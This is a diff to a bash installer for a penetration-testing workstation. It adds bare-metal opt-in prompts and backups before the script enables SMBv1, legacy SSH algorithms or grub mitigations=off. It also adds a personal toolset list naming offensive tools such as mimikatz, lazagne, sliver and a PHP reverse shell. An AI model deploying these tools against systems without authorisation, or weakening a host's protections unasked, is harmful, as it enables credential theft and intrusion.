-  fi
-  dashboard_plain "$@"
-}
+dashboard() { dashboard_plain "$@"; }
 
 dashboard_plain() {
   local inst="${1:-0}" tot="${2:-0}" dr=""
@@ -3617,6 +3469,11 @@ cmd_doctor() {
     [ -z "$HW_CHASSIS" ] && _r info "Chassis" "not reported by firmware"
   fi
   _r ok "Kernel" "$(uname -r)"
+  case "$ARCH_DEB" in
+    amd64) _r ok "CPU arch" "x86_64 (amd64) — all tools supported" ;;
+    arm64) _r warn "CPU arch" "arm64 — apt tools work; prebuilt-binary tools are chosen per arch, a few are skipped (GoPhish, Nessus, …)" ;;
+    *)     _r warn "CPU arch" "$ARCH_DEB — untested; many prebuilt tools will be skipped" ;;
+  esac
   _r ok "$APP_NAME" "v${VERSION}"
   if [ "$ENGINE_DOCKER" = "not installed" ]; then _r bad "Docker" "not installed  (./${APP_CMD} container docker)"; else _r ok "Docker" "$ENGINE_DOCKER"; fi
   if [ "$ENGINE_PODMAN" = "not installed" ]; then _r bad "Podman" "not installed  (./${APP_CMD} container podman)"; else _r ok "Podman" "$ENGINE_PODMAN"; fi
@@ -3626,10 +3483,8 @@ cmd_doctor() {
   [ -n "$iv_l" ] && _r ok "Impacket" "latest v${iv_l}  (*.py)" || _r bad "Impacket" "latest not installed"
   local t
   for t in git curl wget go pipx python3 sudo; do
-    if command -v "$t" &>/dev/null; then _r ok "$t" "$(command -v "$t")"; else _r bad "$t" "missing"; fi
+    if [ -n "$(type -P "$t")" ]; then _r ok "$t" "$(type -P "$t")"; else _r bad "$t" "missing"; fi
   done
-  python3 -I -c 'import rich' 2>/dev/null && _r ok "rich (UI)" "installed" || _r bad "rich (UI)" "missing — sudo apt install python3-rich  (enables the modern interface)"
-  if $UI_ON && printf '%s\n' "${rows[@]}" | ui rows title="Environment check"; then return 0; fi
   echo -e "${BOLD}Environment check${NC}\n"
   local r kind label detail m
   for r in "${rows[@]}"; do
@@ -3644,16 +3499,6 @@ cmd_doctor() {
 cmd_search() {
   local q="${*:-}" cat key n=0
   if [ -z "$q" ]; then error "Usage: ./${APP_CMD} search <term>"; return 1; fi
-  if $UI_ON; then
-    scan_tool_counts
-    local hits
-    hits="$(for cat in "${CATEGORY_KEYS[@]}"; do for key in ${CATEGORY_TOOLS[$cat]}; do
-      if [[ "${key,,} ${TOOL_NAME[$key],,} ${TOOL_DESC[$key],,}" == *"${q,,}"* ]]; then
-        printf '%s\x1f%s\x1f%s\x1f%s\x1f%s\n' "${CATEGORY_LABEL[$cat]} (${cat})" "${TOOL_NAME[$key]}" "$(tool_state_code "$key")" "$(tool_version_plain "$key")" "${TOOL_DESC[$key]}"
-      fi; done; done)"
-    [ -z "$hits" ] && { warn "No tools match '$q'."; return 1; }
-    printf '%s\n' "$hits" | ui tools footer="{n} match(es). Install with: ./${APP_CMD} install <category> <tool>" && return 0
-  fi
   for cat in "${CATEGORY_KEYS[@]}"; do
     for key in ${CATEGORY_TOOLS[$cat]}; do
       if [[ "${key,,} ${TOOL_NAME[$key],,} ${TOOL_DESC[$key],,}" == *"${q,,}"* ]]; then
@@ -3700,6 +3545,8 @@ sys_apt_ensure() {
   local p
   for p in "$@"; do
     is_installed_apt "$p" && { skip "$p"; continue; }
+    # Package names differ between Kali and Parrot repos — don't fail the whole run over one.
+    if [ "$DRY_RUN" != true ] && ! apt_available "$p"; then skipn "$p (not in this distro's apt repos)"; continue; fi
     apt_install "$p"
   done
 }
@@ -3743,31 +3590,49 @@ sys_fix_sources() {
   info "Repo fixed in $f (deb-src + non-free-firmware). Backup: ${f}.pmk.bak"
 }
 
+# _etc_backup <file> — keep ONE pristine copy next to the file the first time redforge edits it
+_etc_backup() { [ -f "$1" ] && [ ! -e "$1.redforge.bak" ] && sudo cp -p "$1" "$1.redforge.bak"; return 0; }
+
 sys_fix_smbconf() {
   local f=/etc/samba/smb.conf
   [ -f "$f" ] || { skip "smb.conf (not present)"; return 0; }
   grep -qi 'client min protocol = LANMAN1' "$f" && { skip "smb.conf LANMAN1 (already set)"; return 0; }
+  if is_bare_metal && [ -z "${RF_OPTIN:-}" ]; then
+    # Lowers the SMB *client* floor to SMBv1 for every share this machine ever connects to.
+    warn "Bare metal: this lets smbclient/mount.cifs fall back to SMBv1 (LANMAN1) for ALL servers, not just lab targets."
+    _ask_yn "Allow SMBv1 client connections on this physical machine?" n || { skipn "smb.conf LANMAN1 (bare metal — left at the safe default; opt in with './${APP_CMD} fix smb')"; return 0; }
+  fi
   if [ "$DRY_RUN" = true ]; then
     echo -e "${DIM}[dry-run]${NC} would set 'client min protocol = LANMAN1' in $f"
     return 0
   fi
+  _etc_backup "$f"
   if grep -qiE '^\s*client min protocol' "$f"; then
     sudo sed -i -E 's/^\s*client min protocol =.*/   client min protocol = LANMAN1/I' "$f"
   else
     sudo sed -i '/^\[global\]/a\   client min protocol = LANMAN1' "$f"
   fi
-  info "smb.conf: client min protocol = LANMAN1 (lets smbclient talk to legacy SMBv1 hosts)"
+  info "smb.conf: client min protocol = LANMAN1 (lets smbclient talk to legacy SMBv1 hosts). Original saved as ${f}.redforge.bak"
 }
 
 sys_fix_binfmt() {
+  # Modern systemd mounts binfmt_misc on demand; only act when it genuinely isn't available.
   if [ "$DRY_RUN" = true ]; then
-    echo -e "${DIM}[dry-run]${NC} would load + mount binfmt_misc and persist it in /etc/fstab"
+    echo -e "${DIM}[dry-run]${NC} would make sure binfmt_misc is mounted (skipped when it already is; /etc/fstab is only edited on a VM, with a backup)"
     return 0
   fi
-  lsmod | grep -qi binfmt_misc || sudo modprobe binfmt_misc 2>/dev/null || true
-  grep -qi binfmt_misc /etc/fstab || echo 'binfmt_misc /proc/sys/fs/binfmt_misc binfmt_misc defaults 0 0' | sudo tee -a /etc/fstab >/dev/null
-  mount | grep -qi binfmt_misc || sudo mount binfmt_misc 2>/dev/null || true
-  info "binfmt_misc loaded, mounted, and persisted in /etc/fstab."
+  if [ -e /proc/sys/fs/binfmt_misc/status ]; then skip "binfmt_misc (already mounted)"; return 0; fi
+  grep -qi binfmt_misc < <(lsmod) || sudo modprobe binfmt_misc 2>/dev/null || true
+  grep -qi binfmt_misc < <(mount) || sudo mount binfmt_misc 2>/dev/null || true
+  if is_bare_metal; then
+    info "binfmt_misc mounted for this boot (/etc/fstab left untouched on bare metal)."
+    return 0
+  fi
+  if ! grep -qi binfmt_misc /etc/fstab; then
+    _etc_backup /etc/fstab
+    echo 'binfmt_misc /proc/sys/fs/binfmt_misc binfmt_misc defaults 0 0' | sudo tee -a /etc/fstab >/dev/null
+  fi
+  info "binfmt_misc loaded, mounted, and persisted in /etc/fstab (backup: /etc/fstab.redforge.bak)."
 }
 
 # ── VM guest tools (reuses the optimize-category installer) ────
@@ -3777,14 +3642,14 @@ sys_vm_guest_tools() { sys_platform_setup; }
 is_kali()   { [ "$DISTRO_ID" = "kali" ]; }
 is_parrot() { [ "$DISTRO_ID" = "parrot" ]; }
 # skipn "<what>" — like skip(), for steps that simply don't apply
-skipn() { if $UI_ON; then echo -e "${DIM}• $1 — skipping${NC}"; else echo -e "${DIM}[=]${NC} $1 — skipping"; fi; }
+skipn() { echo -e "${DIM}[=]${NC} $1 — skipping"; }
 # kali_only "<what>" — returns 1 (and says so) when not on Kali
 kali_only() { is_kali && return 0; skipn "$1 (Kali-only — not needed on $(distro_label))"; return 1; }
 
 # Download a URL to a temp file; echo the path (empty + rc 1 on failure).
 _fetch_tmp() {
   local t; t="$(mktemp)" || return 1
-  if curl -fsSL "$1" -o "$t" 2>/dev/null && [ -s "$t" ]; then echo "$t"; else rm -f "$t"; return 1; fi
+  if rf_dl "$1" "$t" && [ -s "$t" ]; then echo "$t"; else rm -f "$t"; return 1; fi
 }
 
 # Kali archive signing key — pimpmykali's new_kali_signingkey. Instead
@@ -3793,7 +3658,7 @@ _fetch_tmp() {
 sys_kali_signingkey() {
   kali_only "Kali signing key" || return 0
   local fpr="827C8569F2518CC677FECA1AED65462EC8D5E4C5" dest=/usr/share/keyrings/kali-archive-keyring.gpg
-  if gpg --show-keys --with-colons "$dest" 2>/dev/null | grep -qi "$fpr"; then
+  if grep -qi "$fpr" < <(gpg --show-keys --with-colons "$dest" 2>/dev/null); then
     skip "Kali signing key"; return 0
   fi
   if [ "$DRY_RUN" = true ]; then
@@ -3801,7 +3666,7 @@ sys_kali_signingkey() {
     return 0
   fi
   local t; t="$(_fetch_tmp https://archive.kali.org/archive-keyring.gpg)" || { error "Couldn't download the Kali keyring."; return 1; }
-  if gpg --show-keys --with-colons "$t" 2>/dev/null | grep -qi "$fpr"; then
+  if grep -qi "$fpr" < <(gpg --show-keys --with-colons "$t" 2>/dev/null); then
     sudo install -m 644 "$t" "$dest" && info "Kali signing key installed."
     sys_apt_update
   else
@@ -3828,7 +3693,7 @@ sys_fix_grub() {
   [ -f /etc/default/grub ] || { skipn "grub (/etc/default/grub not found)"; return 0; }
   grep -q 'mitigations=off' /etc/default/grub 2>/dev/null && { skip "grub mitigations=off (already set)"; return 0; }
   { [ -x /usr/sbin/update-grub ] || command -v update-grub >/dev/null 2>&1; } || { warn "update-grub not found — skipping grub tweak."; return 0; }
-  if is_bare_metal; then
+  if is_bare_metal && [ -z "${RF_OPTIN:-}" ]; then
     # On real hardware this switches off the Spectre/Meltdown-class CPU
     # protections — fine on a throwaway lab VM, a real risk on a physical machine.
     warn "Bare metal: mitigations=off would disable CPU vulnerability protections (Spectre/Meltdown) on this physical machine."
@@ -3863,8 +3728,12 @@ sys_fix_ssh_widecompat() {
   local src=/usr/share/kali-defaults/etc/ssh/ssh_config.d/kali-wide-compat.conf
   [ -f "$src" ] || { skipn "SSH wide-compat (kali-defaults file not present on $(distro_label))"; return 0; }
   [ -f /etc/ssh/ssh_config.d/kali-wide-compat.conf ] && { skip "SSH wide-compat"; return 0; }
+  if is_bare_metal && [ -z "${RF_OPTIN:-}" ]; then
+    warn "Bare metal: this re-enables legacy/weak SSH algorithms for every ssh connection this machine makes."
+    _ask_yn "Install the SSH wide-compat client config on this physical machine?" n || { skipn "SSH wide-compat (bare metal — left at the safe default)"; return 0; }
+  fi
+  # Client-side config only — it takes effect on the next ssh connection; the ssh server is not touched.
   dry_or_run "Installing SSH wide-compat config" sudo cp -f "$src" /etc/ssh/ssh_config.d/kali-wide-compat.conf
-  systemctl is-active --quiet ssh 2>/dev/null && dry_or_run "Restarting ssh" sudo systemctl restart ssh
 }
 
 # Replace nmap's broken clamav-exec.nse / http-shellshock.nse with the
@@ -3905,7 +3774,7 @@ _compose_pkg_install() {   # docker compose package, first one this distro has
 _install_docker_engine() {
   if [ "$DOCKER_IS_SHIM" = true ]; then
     warn "'docker' is currently the podman-docker shim — docker.io conflicts with it."
-    if [ -t 0 ]; then
+    if [ -t 0 ] && [ "$ASSUME_YES" != true ]; then
       read -rp "$(echo -e "${CYAN}?${NC} Remove podman-docker and install real Docker? [y/N]: ")" a
       [[ "$a" =~ ^[Yy]$ ]] || { warn "Cancelled — nothing changed."; return 1; }
       dry_or_run "Removing podman-docker shim" sudo apt-get remove -y -qq podman-docker || return 1
@@ -3917,7 +3786,7 @@ _install_docker_engine() {
   is_installed_apt docker.io && skip "docker.io" || apt_install docker.io || return 1
   _compose_pkg_install
   dry_or_run "Enabling Docker service" sudo systemctl enable --now docker
-  if ! id -nG | tr ' ' '\n' | grep -qx docker; then
+  if ! grep -qx docker < <(id -nG | tr ' ' '\n'); then
     dry_or_run "Adding $(whoami) to the docker group" sudo usermod -aG docker "$(whoami)"
     warn "Log out/in for the docker group to apply. Note: docker-group members are effectively root on this machine."
   fi
@@ -3927,7 +3796,7 @@ _install_podman_engine() {
   is_installed_apt podman && skip "podman" || apt_install podman || return 1
   sys_apt_ensure uidmap
   is_installed_apt podman-compose && skip "podman-compose" || apt_install podman-compose
-  if ! _engine_have_real_docker && [ "$DOCKER_IS_SHIM" != true ] && [ -t 0 ]; then
+  if ! _engine_have_real_docker && [ "$DOCKER_IS_SHIM" != true ] && [ -t 0 ] && [ "$ASSUME_YES" != true ]; then
     read -rp "$(echo -e "${CYAN}?${NC} Also install the 'docker' command alias (podman-docker) so docker CLI commands run Podman? [y/N]: ")" a
     [[ "$a" =~ ^[Yy]$ ]] && apt_install podman-docker
   fi
@@ -3940,7 +3809,7 @@ sys_install_container_engine() {
   step "Container engines — docker: ${ENGINE_DOCKER} | podman: ${ENGINE_PODMAN}"
   command -v podman >/dev/null 2>&1 && def="podman"
   if [ -z "$want" ]; then
-    if [ -t 0 ]; then
+    if [ -t 0 ] && [ "$ASSUME_YES" != true ]; then
       echo -e "\n  ${GREEN}1)${NC} Podman  ${DIM}— rootless, no daemon, no root-equivalent group${NC}"
       echo -e "  ${GREEN}2)${NC} Docker  ${DIM}— most tutorials/compose files assume it${NC}"
       echo -e "  ${GREEN}3)${NC} Both"
@@ -3995,10 +3864,10 @@ sys_install_chrome() {
 
 _ghidra_install() {
   local url t d=/opt/ghidra
-  url="$(curl -fsSL https://api.github.com/repos/NationalSecurityAgency/ghidra/releases/latest | grep -Po '"browser_download_url":\s*"\K[^"]*\.zip' | head -1)"
+  url="$(rf_gh_asset NationalSecurityAgency/ghidra '\.zip')"
   [ -n "$url" ] || { echo "couldn't resolve latest Ghidra release"; return 1; }
   t="$(mktemp -d)" || return 1
-  wget -q "$url" -O "$t/ghidra.zip" && unzip -qq -o "$t/ghidra.zip" -d "$t" || { rm -rf "$t"; return 1; }
+  rf_dl "$url" "$t/ghidra.zip" && unzip -qq -o "$t/ghidra.zip" -d "$t" || { rm -rf "$t"; return 1; }
   sudo rm -rf "$d"; sudo mkdir -p "$d"
   sudo mv "$t"/ghidra_*/* "$d"/
   sudo ln -sf "$d/ghidraRun" /usr/local/bin/ghidra
@@ -4031,7 +3900,7 @@ sys_install_waybackrust() {
 
 _vscode_install() {
   sudo apt-get install -y -qq wget gpg apt-transport-https || return 1
-  wget -qO- https://packages.microsoft.com/keys/microsoft.asc | gpg --dearmor | sudo tee /etc/apt/keyrings/packages.microsoft.gpg >/dev/null || return 1
+  rf_apt_key https://packages.microsoft.com/keys/microsoft.asc /etc/apt/keyrings/packages.microsoft.gpg dearmor || return 1
   echo "deb [arch=amd64,arm64,armhf signed-by=/etc/apt/keyrings/packages.microsoft.gpg] https://packages.microsoft.com/repos/code stable main" \
     | sudo tee /etc/apt/sources.list.d/vscode.list >/dev/null
   sudo apt-get update -qq && sudo apt-get install -y -qq code
@@ -4052,7 +3921,7 @@ _spike_install() {
 }
 sys_fix_spike() {
   kali_only "spike 2.9 pin" || return 0
-  dpkg -s spike 2>/dev/null | grep -q '^Version: 2.9-1kali6' && { skip "spike 2.9"; return 0; }
+  grep -q '^Version: 2.9-1kali6' < <(dpkg -s spike 2>/dev/null) && { skip "spike 2.9"; return 0; }
   dry_or_run "Installing spike 2.9 (pinned + held)" _spike_install
 }
 
@@ -4062,13 +3931,13 @@ sys_apt_or_go() {
   local bin="$1" pkg="$2" mod="$3"
   command -v "$bin" >/dev/null 2>&1 && { skip "$bin"; return 0; }
   if apt_available "$pkg"; then apt_install "$pkg"
-  elif command -v go >/dev/null 2>&1; then dry_or_run "go install $bin" go install "${mod}@latest"
+  elif command -v go >/dev/null 2>&1; then dry_or_run "go install $bin" go install "$(rf_go_spec "$mod")"
   else warn "$bin: not in apt and Go isn't installed."; fi
 }
 
 # Tools pimpmykali's fix_missing installs that pentestkit already has
 # installers for — reuse them (skips cleanly when already installed).
-NEWVM_TOOLS="impacket_stable impacket netexec peass_ng chisel proxychains_ng mitm6 amass sqlmap hydra wfuzz ffuf gobuster enum4linux_ng theharvester plumhound"
+NEWVM_TOOLS="impacket_stable impacket netexec peass_ng chisel proxychains_ng mitm6 amass sqlmap hydra wfuzz ffuf gobuster enum4linux_ng theharvester plumhound remmina xfreerdp3 masscan naabu"
 sys_newvm_tools() {
   local k
   for k in $NEWVM_TOOLS; do
@@ -4077,10 +3946,58 @@ sys_newvm_tools() {
   done
 }
 
+# ── Personal toolset — your own pick, installed on every new VM ──
+# Edit this list to add/remove what `newvm` brings along for you.
+MY_TOOLSET="netcat64 ligolo_ng rubeus mimikatz php_reverse_shell pkinit_tools pywhisker \
+targeted_kerberoast sliver lazagne sysinternals certify updog adidnsdump soapy \
+adwsdomaindump bofhound inveigh domain_password_spray trevorspray smb_killer udpz \
+rusthound penelope rlwrap pre2k bloodhound bloodhound_ctl \
+bloodyad naabu nuclei httpx katana feroxbuster dirsearch bloodbash"
+sys_my_toolset() {
+  local k
+  step "Personal toolset"
+  for k in $MY_TOOLSET; do
+    if [ -z "${TOOL_NAME[$k]:-}" ]; then
+      warn "MY_TOOLSET: unknown tool key '$k' — skipping."
+      continue
+    fi
+    install_tool "$k"
+  done
+}
+
+# Which category a tool key lives under — MY_TOOLSET doesn't track this
+# itself, so look it up from CATEGORY_TOOLS for display purposes only.
+_toolset_category_of() {
+  local k="$1" cat
+  for cat in "${CATEGORY_KEYS[@]}"; do
+    [[ " ${CATEGORY_TOOLS[$cat]} " == *" $k "* ]] && { echo "$cat"; return 0; }
+  done
+  return 1
+}
+
+# Lists what `my-toolset` / `newvm`'s personal-toolset step would install,
+# with live install status — doesn't install anything.
+sys_my_toolset_list() {
+  banner
+  local k cat n=0
+  for k in $MY_TOOLSET; do
+    if [ -z "${TOOL_NAME[$k]:-}" ]; then
+      warn "MY_TOOLSET: unknown tool key '$k'"
+      continue
+    fi
+    cat="$(_toolset_category_of "$k")"
+    printf "  ${GREEN}%-26s${NC} $(tool_status_badge "$k") ${DIM}[%s]${NC}\n" "${TOOL_NAME[$k]}" "${cat:-?}"
+    echo -e "      ${DIM}${TOOL_DESC[$k]}${NC}"
+    n=$((n+1))
+  done
+  echo -e "\n${DIM}${n} tool(s) in your personal toolset (edit MY_TOOLSET in the script to change). Install with: ./${APP_CMD} my-toolset${NC}"
+}
+
 # ── the "fix missing" full-parity bundle (pimpmykali fix_all) ──
 sys_fix_missing() {
   ensure_sudo
   step "Fix missing — full system setup on $(distro_label) (this can take a while)"
+  apt_wait_lock
   sys_kali_signingkey
   sys_apt_update
   sys_fix_sources
@@ -4095,7 +4012,7 @@ sys_fix_missing() {
   sys_apt_ensure build-essential dkms "linux-headers-$(uname -r)" golang-go pipx \
                  python3-venv python3-pip python3-setuptools python3-dev libssl-dev net-tools \
                  dnsutils jq git curl wget unzip virt-what cifs-utils dbus-x11 seclists wordlists \
-                 autogen automake libu2f-udev libwacom-common libguestfs-tools nmap python3-rich
+                 autogen automake libu2f-udev libwacom-common libguestfs-tools nmap
   step "Everyday tools"
   sys_apt_ensure gedit htop locate flameshot sshuttle neo4j set gcc-mingw-w64-x86-64-win32 \
                  python3-pyftpdlib python3-future enum4linux
@@ -4151,25 +4068,39 @@ sys_enable_root_login() {
 
 # ── New VM Setup (the pimpmykali "N" flow, adapted) ───────────
 sys_new_vm_setup() {
-  if [ "$DRY_RUN" != true ] && [ -t 0 ]; then
+  if [ "$DRY_RUN" != true ] && [ -t 0 ] && [ "$ASSUME_YES" != true ]; then
     echo -e "\n${CYAN}New VM Setup${NC} (the pimpmykali 'N' flow, adapted for $(distro_label)) runs:"
     echo -e "  ${DIM}signing key (Kali) → apt update → sources/grub/smb/binfmt/ssh fixes → dev packages${NC}"
     echo -e "  ${DIM}→ rockyou, go/pipx, nmap NSE fixes → docker/podman compose → chrome, ghidra, vscode,${NC}"
-    echo -e "  ${DIM}  gowitness, netexec & other tools → VM guest tools / bare-metal hardware setup → autoremove → fix-broken${NC}"
+    echo -e "  ${DIM}  gowitness, netexec, remmina/xfreerdp3, masscan/naabu & other tools → your personal toolset → VM guest tools / bare-metal hardware setup → autoremove → fix-broken${NC}"
+    if is_bare_metal; then
+      echo -e "  ${YELLOW}Bare metal:${NC} ${DIM}changes are limited to packages, ~/Desktop/Tools, the docker group and (Kali) the apt sources, backed up.${NC}"
+      echo -e "  ${DIM}Left alone unless you opt in: grub mitigations=off, sleep/lock settings, SMBv1, legacy SSH algorithms, /etc/fstab, NVIDIA driver.${NC}"
+      echo -e "  ${DIM}Consider a Timeshift snapshot first (./${APP_CMD} hardware offers to install it).${NC}"
+    fi
     read -rp "$(echo -e "${CYAN}?${NC} Proceed? [y/N]: ")" c
     [[ "$c" =~ ^[Yy]$ ]] || { warn "Cancelled."; return 0; }
   fi
+  report_begin
   sys_fix_missing
-  if [ "$DRY_RUN" != true ] && [ -t 0 ] && is_kali; then
+  if [ "$DRY_RUN" = true ] || [ ! -t 0 ] || [ "$ASSUME_YES" = true ]; then
+    sys_my_toolset
+  else
+    read -rp "$(echo -e "${CYAN}?${NC} Also install your personal toolset (${YELLOW}$(echo $MY_TOOLSET | wc -w)${NC} tools)? [Y/n]: ")" mt
+    [[ "$mt" =~ ^[Nn]$ ]] || sys_my_toolset
+  fi
+  if [ "$DRY_RUN" != true ] && [ -t 0 ] && [ "$ASSUME_YES" != true ] && is_kali; then
     read -rp "$(echo -e "${CYAN}?${NC} Also enable root login? (off by default) [y/N]: ")" r
     [[ "$r" =~ ^[Yy]$ ]] && sys_enable_root_login
   fi
+  local _rr=0
+  run_report || _rr=1
   if is_bare_metal; then info "New system setup complete — a reboot is recommended (firmware/drivers)."
   else info "New VM Setup complete — a reboot is recommended (grub + guest tools)."; fi
   if [ "$(id_next_stage)" = init ]; then
     info "Next: replace the default kali/parrot user and set a hostname — ./${APP_CMD} identity"
   fi
-  return 0
+  return $_rr
 }
 
 # ── fastest-mirror speedtest (ported from pimpmykali-mirrors) ──
@@ -4487,11 +4418,11 @@ id_next_stage() {
   local me; me="$(whoami)"
   if [ -n "$PMP_NEW_USER" ] && [ "$me" = "$PMP_NEW_USER" ]; then
     id "${PMP_TEMP_ADMIN:-temp_admin}" &>/dev/null && { echo cleanup; return; }
-    echo done; return
+    echo 'done'; return
   fi
   if [ -n "$PMP_TEMP_ADMIN" ] && [ "$me" = "$PMP_TEMP_ADMIN" ]; then echo rename; return; fi
   if [ "$me" = kali ] || [ "$me" = parrot ]; then echo init; return; fi
-  if id kali &>/dev/null || id parrot &>/dev/null; then echo init; else echo done; fi
+  if id kali &>/dev/null || id parrot &>/dev/null; then echo init; else echo 'done'; fi
 }
 id_next_stage_label() {
   case "$(id_next_stage)" in
@@ -4620,6 +4551,7 @@ hw_summary() {
 _ask_yn() {
   local def="${2:-n}" a
   if [ "$DRY_RUN" = true ]; then echo -e "${DIM}[dry-run]${NC} would ask: $1"; return 1; fi
+  [ "$ASSUME_YES" = true ] && { [ "$def" = y ]; return; }   # --yes: take the default answer
   [ -t 0 ] || { [ "$def" = y ]; return; }
   read -rp "$(echo -e "${CYAN}?${NC} $1 [$([ "$def" = y ] && echo Y/n || echo y/N)]: ")" a
   case "$a" in [Yy]*) return 0 ;; [Nn]*) return 1 ;; *) [ "$def" = y ] ;; esac
@@ -4666,8 +4598,8 @@ sys_baremetal_setup() {
   # 4) GPU compute for hashcat/john (only asked about if a GPU was found)
   case " $HW_GPUS " in
     *" nvidia "*)
-      if _ask_yn "NVIDIA GPU found — install the proprietary driver + CUDA toolkit (for hashcat)?"; then
-        _sb_note; sys_apt_ensure nvidia-driver nvidia-cuda-toolkit
+      if _ask_yn "NVIDIA GPU found — install the proprietary driver + OpenCL runtime (for hashcat)?"; then
+        _sb_note; sys_apt_ensure nvidia-driver nvidia-opencl-icd nvidia-smi
         warn "Reboot, then check with: nvidia-smi   and   hashcat -I"
       fi ;;
   esac
@@ -4738,9 +4670,8 @@ sys_fix_brokenxfce() {
 # Lin/WinPEAS release binaries → /opt/linpeas, /opt/winpeas (asset list
 # comes from the GitHub releases API, so new builds are picked up).
 _peas_opt_install() {
-  local json urls url f dest
-  json="$(curl -fsSL https://api.github.com/repos/peass-ng/PEASS-ng/releases/latest)" || return 1
-  urls="$(grep -o '"browser_download_url": *"[^"]*"' <<<"$json" | sed -E 's/.*"(https[^"]+)"/\1/')"
+  local urls url f dest tmp
+  urls="$(rf_gh_group peass-ng/PEASS-ng)"
   [ -n "$urls" ] || { echo "no release assets found"; return 1; }
   sudo mkdir -p /opt/linpeas /opt/winpeas
   while IFS= read -r url; do
@@ -4750,7 +4681,9 @@ _peas_opt_install() {
       win[Pp][Ee][Aa][Ss]*) dest=/opt/winpeas ;;
       *) continue ;;
     esac
-    sudo wget -q "$url" -O "$dest/$f" && sudo chmod +x "$dest/$f" || return 1
+    tmp="$(mktemp)" || return 1
+    if rf_dl "$url" "$tmp"; then sudo install -m 755 "$tmp" "$dest/$f"; else rm -f "$tmp"; return 1; fi
+    rm -f "$tmp"
   done <<<"$urls"
 }
 sys_install_peas_opt() {
@@ -4765,7 +4698,7 @@ _vbox_iso_install() {
   local ver iso=/tmp/VBoxGuestAdditions.iso mnt
   ver="$(sudo dmidecode 2>/dev/null | grep -i vboxver | grep -Eo '[[:digit:].]+' | tail -n1)"
   [ -n "$ver" ] || { echo "couldn't read the host VirtualBox version via dmidecode"; return 1; }
-  wget -q "https://download.virtualbox.org/virtualbox/${ver}/VBoxGuestAdditions_${ver}.iso" -O "$iso" || return 1
+  rf_wget -q "https://download.virtualbox.org/virtualbox/${ver}/VBoxGuestAdditions_${ver}.iso" -O "$iso" || return 1
   mnt="$(mktemp -d)"
   sudo mount -o loop "$iso" "$mnt" || { rm -f "$iso"; return 1; }
   sudo cp -f "$mnt/VBoxLinuxAdditions.run" /tmp/ ; sudo umount "$mnt"; rmdir "$mnt"
@@ -4786,7 +4719,7 @@ sys_check_vm() {
       dry_or_run "Reinstalling VirtualBox guest packages" sudo apt-get install --reinstall -y -qq virtualbox-dkms virtualbox-guest-x11
       sys_apt_ensure dmidecode
       dry_or_run "Installing host-matched VirtualBox Guest Additions" _vbox_iso_install
-      if id -nG | tr ' ' '\n' | grep -qx vboxsf; then skip "vboxsf group membership"
+      if grep -qx vboxsf < <(id -nG | tr ' ' '\n'); then skip "vboxsf group membership"
       else dry_or_run "Adding $(whoami) to vboxsf (shared folders)" sudo adduser "$(whoami)" vboxsf
            warn "Log out and back in for shared-folder access."; fi
       warn "A reboot is required for VirtualBox guest additions." ;;
@@ -4829,7 +4762,9 @@ ${CYAN}FIXES${NC}  ./${APP_CMD} fix <item>
   brokenxfce   Reinstall xfce4-settings and reset power management (XFCE only)
   peas         Download Lin/WinPEAS release binaries to /opt/linpeas and /opt/winpeas
   vscode       Install Microsoft VS Code
-  grub         Add mitigations=off to GRUB
+  grub         Add mitigations=off to GRUB (explicit opt-in on bare metal)
+  smb          Allow SMBv1 (LANMAN1) in the smbclient config — for legacy lab targets
+  ssh          Install the Kali SSH wide-compat client config (legacy algorithms)
 EOF
 }
 cmd_fix() {
@@ -4843,7 +4778,9 @@ cmd_fix() {
     brokenxfce)      sys_fix_brokenxfce ;;
     peas)            sys_install_peas_opt ;;
     vscode)          ensure_sudo; sys_install_vscode ;;
-    grub)            ensure_sudo; sys_fix_grub ;;
+    grub)            ensure_sudo; RF_OPTIN=1 sys_fix_grub ;;
+    smb)             ensure_sudo; RF_OPTIN=1 sys_fix_smbconf ;;
+    ssh)             ensure_sudo; RF_OPTIN=1 sys_fix_ssh_widecompat ;;
     ""|list|help)    cmd_fix_list ;;
     *)               error "Unknown fix: $1"; cmd_fix_list; return 1 ;;
   esac
@@ -4858,28 +4795,20 @@ category_menu() {
     scan_tool_counts
     IFS=/ read -r cat_installed cat_total <<<"${SCAN_CAT_COUNTS[$(cat_index "$cat")]}"
     local i=1
-    local keys=(${CATEGORY_TOOLS[$cat]})
-    if $UI_ON && {
-        for key in "${keys[@]}"; do
-          printf '%s\x1f%s\x1f%s\x1f%s\x1f%s\n' "$i" "${TOOL_NAME[$key]}" "$(tool_state_code "$key")" "$(tool_version_plain "$key")" "${TOOL_DESC[$key]}"
-          i=$((i+1))
-        done
-      } | ui menu-cat label="${CATEGORY_LABEL[$cat]}" inst="$cat_installed" total="$cat_total"; then
-      :
-    else
-      banner_plain
-      echo -e "${CYAN}${CATEGORY_LABEL[$cat]}${NC} ${DIM}(${cat_installed}/${cat_total} already installed)${NC}\n"
-      i=1
-      for key in "${keys[@]}"; do
-        echo -e "  ${GREEN}${i})${NC} ${TOOL_NAME[$key]} $(tool_status_badge "$key")"
-        echo -e "     ${DIM}${TOOL_DESC[$key]}${NC}"
-        i=$((i+1))
-      done
-      echo ""
-      echo -e "  ${YELLOW}A)${NC} Install ALL tools in this category"
-      echo -e "  ${YELLOW}B)${NC} Back to categories"
-    fi
+    local keys; read -ra keys <<<"${CATEGORY_TOOLS[$cat]}"
+    banner_plain
+    echo -e "${CYAN}${CATEGORY_LABEL[$cat]}${NC} ${DIM}(${cat_installed}/${cat_total} already installed)${NC}\n"
+    i=1
+    for key in "${keys[@]}"; do
+      echo -e "  ${GREEN}${i})${NC} ${TOOL_NAME[$key]} $(tool_status_badge "$key")"
+      echo -e "     ${DIM}${TOOL_DESC[$key]}${NC}"
+      i=$((i+1))
+    done
     echo ""
+    echo -e "  ${YELLOW}A)${NC} Install ALL tools in this category"
+    echo -e "  ${YELLOW}B)${NC} Back to categories"
+    echo ""
+    echo -e "  ${DIM}Number = install · u<number> (e.g. u3) = uninstall · A = install all · B = back${NC}"
     menu_read "${CYAN}?${NC} Choice: "
 
     case "$choice" in
@@ -4890,6 +4819,17 @@ category_menu() {
         read -rp "$(echo -e "${DIM}Press Enter to continue...${NC}")" _
         ;;
       '') ;;
+      [Uu][0-9]*)
+        local un="${choice#[Uu]}"
+        if [ "$un" -ge 1 ] && [ "$un" -le "${#keys[@]}" ]; then
+          uninstall_tool "${keys[$((un-1))]}"
+          SCAN_DIRTY=1
+          read -rp "$(echo -e "${DIM}Press Enter to continue...${NC}")" _
+        else
+          warn "Invalid choice."
+          sleep 1
+        fi
+        ;;
       *[!0-9]*)
         warn "Invalid choice."
         sleep 1
